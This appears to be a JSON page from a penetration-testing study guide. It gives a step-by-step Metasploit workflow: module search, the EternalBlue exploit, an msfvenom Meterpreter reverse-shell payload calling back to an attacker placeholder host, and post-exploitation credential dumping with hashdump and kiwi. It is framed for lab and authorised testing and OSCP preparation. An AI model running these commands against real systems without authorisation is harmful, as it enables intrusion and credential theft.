@@ -1,0 +1,414 @@
+{
+ "slug": "metasploit",
+ "title": "Metasploit Framework — Search, Exploit, Session",
+ "navTitle": "",
+ "icon": "💥",
+ "sector": "exploitation",
+ "group": "exploitation",
+ "groupLabel": "Exploitation & Payloads",
+ "kind": "workflow",
+ "order": 30,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "metasploit"
+ ],
+ "description": "Metasploit is a workflow, not a magic button. Search with filters, inspect the module and its targets, check before firing, choose the payload and catch it, then treat the session like any other shell. The framework saves time on known CVEs and post-exploitation; it does not replace enumeration, and the exam guide limits how much of a target it may carry.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "metasploit-search-and-inspect",
+   "title": "Search and inspect",
+   "rawTitle": "Search and inspect",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "metasploit-01",
+     "n": "01",
+     "title": "Search with filters, not guesses",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "msfconsole -q\nsearch eternalromance\nsearch eternalromance type:exploit\nsearch type:exploit platform:windows cve:2021 rank:excellent\nsearch ms17_010\nsearchsploit --id ms17_010"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a short list of modules whose platform, CVE and rank match the target. `rank:excellent` and `rank:great` are the ones worth trying first.",
+      "decision": "an exploit matches the version → Step 02. Only auxiliary modules → use them for confirmation, then go back to manual exploitation.",
+      "next": "Step 02.",
+      "mistake": "running the first result. A module for the right CVE but the wrong platform or target build fails and looks like a patched host.",
+      "evidence": "the search query, the module path, and the CVE/version it maps to."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "metasploit-02",
+     "n": "02",
+     "title": "Inspect before you run",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "use exploit/windows/smb/ms17_010_eternalblue\ninfo\noptions\nshow targets\nshow payloads\ncheck"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "required options, the default target, compatible payloads, and `check` reporting the host as vulnerable.",
+      "decision": "`check` says vulnerable → Step 03. `check` says safe or cannot check → do not fire blindly; confirm the version another way.",
+      "next": "Step 03.",
+      "mistake": "assuming `check` is harmless. Some modules' check still sends traffic; read the module docs first.",
+      "evidence": "the module path, the options table, the target, and the `check` output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "metasploit-03",
+     "n": "03",
+     "title": "Configure and launch",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "set RHOSTS <TARGET_IP>\nset RPORT 445\nsetg LHOST <ATTACKER_IP>\nsetg LPORT <LOCAL_PORT>\nrun\njobs"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a confirmed vulnerable target. This sends an exploit; lab or authorised testing only.",
+      "lookFor": "a session opening, or a clear failure with a reason. `setg` makes the attacker address available to later modules in the same console.",
+      "decision": "a session appears → Step 05. No session → read the module output, confirm the target build, and try the alternate target or payload.",
+      "next": "Step 04 if you need a different payload, otherwise Step 05.",
+      "mistake": "setting `LHOST` to `127.0.0.1` or a VPN address the target cannot reach. The target must be able to route back to you.",
+      "evidence": "the module, all options, the run output, and the session id."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "metasploit-04",
+     "n": "04",
+     "title": "Choose the payload and catch it",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "show payloads\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST <ATTACKER_IP>\nset LPORT <LOCAL_PORT>\nexploit"
+      },
+      {
+       "lang": "bash",
+       "code": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f exe -o shell.exe\nmsfconsole -q -x \"use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST <ATTACKER_IP>; set LPORT <LOCAL_PORT>; run\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a handler listening before the payload runs, and a session once it does. Staged payloads fetch the second stage; stageless (`_shell`/`_meterpreter` with `reverse_tcp` vs `reverse_https`) trade size for reliability.",
+      "decision": "the handler catches → Step 05. No callback → check the listener address, the target egress path, and whether the payload architecture matches the host.",
+      "next": "Step 05.",
+      "mistake": "starting the handler after the exploit, or letting a firewall block the chosen port. Start the listener first and pick an allowed egress port.",
+      "evidence": "the payload, the handler options, the listener, and the session."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "metasploit-use-the-session",
+   "title": "Use the session",
+   "rawTitle": "Use the session",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "metasploit-05",
+     "n": "05",
+     "title": "Work the session",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "sessions -l\nsessions -i 1\nsysinfo\ngetuid\nshell\nbackground"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the session user, the OS build, and an interactive shell. `background` returns to the console without killing the session.",
+      "decision": "low privilege → Step 06 and local enumeration. Already SYSTEM/root → capture proof and move to credentials and pivoting.",
+      "next": "Step 06.",
+      "mistake": "running `shell` and then closing the terminal. Use `background` to keep the session alive while you work.",
+      "evidence": "`sysinfo`, `getuid`, and the session id."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "metasploit-06",
+     "n": "06",
+     "title": "Post-exploitation and loot",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "getsystem\nhashdump\nrun post/windows/gather/checkvm\nrun post/windows/gather/enum_applications\nrun post/multi/recon/local_exploit_suggester\nloot\nscreenshots"
+      },
+      {
+       "lang": "text",
+       "code": "load kiwi\ncreds_all"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an established session. Credential dumping is noisy and changes the target; authorised testing only.",
+      "lookFor": "hashes, application versions, missing patches, and a privilege path the suggester proposes. Treat every result as a lead to verify, not a guaranteed escalation.",
+      "decision": "hashes obtained → crack or pass them. A local exploit suggested → validate it manually before running. No path → fall back to the manual privilege-escalation page.",
+      "next": "the matching privesc or credential page, or Step 07 to record it.",
+      "mistake": "firing `getsystem` and assuming SYSTEM on every build. It depends on the token and the module; confirm with `getuid`.",
+      "evidence": "the dumped hashes (redacted), the module output, and the resulting privilege level."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "metasploit-07",
+     "n": "07",
+     "title": "Record, then clean up",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "text",
+       "code": "db_status\nworkspace -a <ENGAGEMENT>\ndb_nmap -sV -p- <TARGET_IP>\nhosts\nservices\nvulns\nloot\nnotes -a \"EternalBlue session as NT AUTHORITY\\\\SYSTEM\"\nsessions -k\nexit"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "hosts, services and loot stored against one workspace, and a notes line that turns the session into a reportable finding.",
+      "decision": "the engagement is recorded → export the workspace (`db_export -f xml`) and write the finding. Finished with the target → kill the session and remove uploaded payloads.",
+      "next": "reporting.",
+      "mistake": "leaving the database empty and relying on scrollback. Start a workspace before the first scan so every result is attached to the engagement.",
+      "evidence": "the workspace name, `db_export`, the notes, and the cleanup commands."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "metasploit",
+     "tags": [
+      "metasploit"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "metasploit-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Search returns many modules",
+       "Filter by platform/CVE/rank (Step 01)",
+       "Run the first result"
+      ],
+      [
+       "`check` says safe",
+       "Verify the version another way",
+       "Fire anyway"
+      ],
+      [
+       "No session after `run`",
+       "Read output, fix `LHOST`/target",
+       "Re-run blindly"
+      ],
+      [
+       "Session is low privilege",
+       "Local enumeration + suggester (Step 06)",
+       "Assume `getsystem` works"
+      ],
+      [
+       "Hashes dumped",
+       "Crack or pass them",
+       "Paste them unredacted"
+      ],
+      [
+       "Exam target",
+       "Check the current Metasploit allowance",
+       "Use it on every machine"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "metasploit-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`no session created`",
+       "Wrong target/build or unreachable `LHOST`",
+       "Re-check version and routing"
+      ],
+      [
+       "Handler never receives",
+       "Listener started after the payload",
+       "Start handler first"
+      ],
+      [
+       "Session dies immediately",
+       "Payload architecture mismatch",
+       "Match x86/x64"
+      ],
+      [
+       "`getsystem` does nothing",
+       "Token/module unsupported",
+       "Use the suggester or manual privesc"
+      ],
+      [
+       "`db_nmap` fails",
+       "Database not initialised",
+       "`msfdb init`, then `db_status`"
+      ],
+      [
+       "Module not found",
+       "Outdated framework",
+       "`apt update && apt install metasploit-framework`"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "metasploit-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The search query and module path, with the CVE and affected version.",
+      "The full options table and `check` output.",
+      "The payload, handler, and session id.",
+      "`sysinfo`, `getuid`, and the privilege level reached.",
+      "Stored loot, workspace export, and the cleanup commands."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "metasploit-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`msfconsole -h`, `msfvenom -h`.",
+      "Metasploit documentation:",
+      "Metasploit Unleashed:",
+      "OSCP exam guide:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "metasploit-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `msfconsole` and `msfvenom`. No target was contacted, so every step is **Documented**. Module availability, target compatibility and `check` behaviour are environment dependent; Steps 03, 04 and 06 are **Advanced** and change the target. The OSCP guide restricts Metasploit/Meterpreter use to a limited number of exam machines — confirm the current rule for your sitting before relying on it."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 7,
+ "commandCount": 9
+}
